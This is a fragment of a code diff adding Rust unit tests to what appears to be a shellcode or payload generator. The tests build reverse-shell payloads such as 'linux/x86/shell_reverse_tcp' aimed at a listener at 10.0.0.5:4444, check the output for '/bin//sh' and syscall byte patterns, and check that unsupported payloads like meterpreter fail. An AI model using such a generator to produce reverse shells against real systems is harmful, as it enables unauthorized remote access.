         assert_eq!(&sc[29..34], &[0x68, 0x02, 0x00, 0x11, 0x5c]);
         assert!(sc.windows(10).any(|w| w == b"\x68n/sh\x68//bi"));
         assert_eq!(&sc[sc.len() - 2..], &[0xcd, 0x80]);
+        let custom = shellcode_with(
+            "linux/x86/shell_reverse_tcp",
+            &Options {
+                lhost: "10.0.0.5".into(),
+                lport: 4444,
+                cmd: Some("id".into()),
+                ..Options::default()
+            },
+        )
+        .unwrap();
+        assert!(custom.windows(5).any(|w| w == b"\x68//id"));
+        assert!(!custom.windows(2).any(|w| w == b"/b"));
     }
 
     #[test]
@@ -497,11 +1032,16 @@ mod tests {
             Output::Text(t) => assert!(!t.is_empty() && !t.contains('\n')),
             _ => panic!("text expected"),
         }
-        assert!(build("windows/x64/meterpreter/reverse_tcp", "127.0.0.1", 4444, None).is_err());
+        let err = build("windows/x64/meterpreter_reverse_tcp", "127.0.0.1", 4444, None)
+            .err()
+            .unwrap()
+            .to_string();
+        assert!(err.contains("unsupported payload") && err.contains("meterpreter"));
         assert!(build("linux/x64/shell_reverse_tcp", "example.com", 4444, None).is_err());
         assert!(build("linux/x64/shell_reverse_tcp", "127.0.0.1", 0, None).is_err());
         assert!(build("linux/x64/shell_reverse_tcp", "127.0.0.1", 4444, Some("nope")).is_err());
         assert!(build("windows/shell_reverse_tcp", "127.0.0.1", 4444, Some("exe")).is_err());
         assert!(build("windows/x64/shell_reverse_tcp", "127.0.0.1", 4444, Some("elf")).is_err());
+        assert!(build("linux/armle/shell_reverse_tcp", "127.0.0.1", 4444, Some("elf")).is_err());
     }
 }
